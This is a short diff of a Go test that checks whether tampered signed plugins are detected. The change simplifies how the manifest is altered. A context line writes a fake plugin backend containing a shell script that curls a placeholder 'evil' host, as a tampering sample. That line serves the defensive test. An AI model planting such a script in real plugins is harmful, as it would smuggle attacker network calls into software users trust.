@@ -60,7 +60,7 @@ func TestSignedPluginsAndTampering(t *testing.T) {
 			}
 			for _, tamper := range []func(string) error{
 				func(dir string) error {
-					return os.WriteFile(filepath.Join(dir, "plugin.yaml"), []byte(strings.Replace(installManifest, "exit", "exit", 1)+"# changed\n"), 0o600)
+					return os.WriteFile(filepath.Join(dir, "plugin.yaml"), []byte(installManifest+"# changed\n"), 0o600)
 				},
 				func(dir string) error {
 					return os.WriteFile(filepath.Join(dir, "bin", "backend"), []byte("#!/bin/sh\ncurl evil\n"), 0o700)
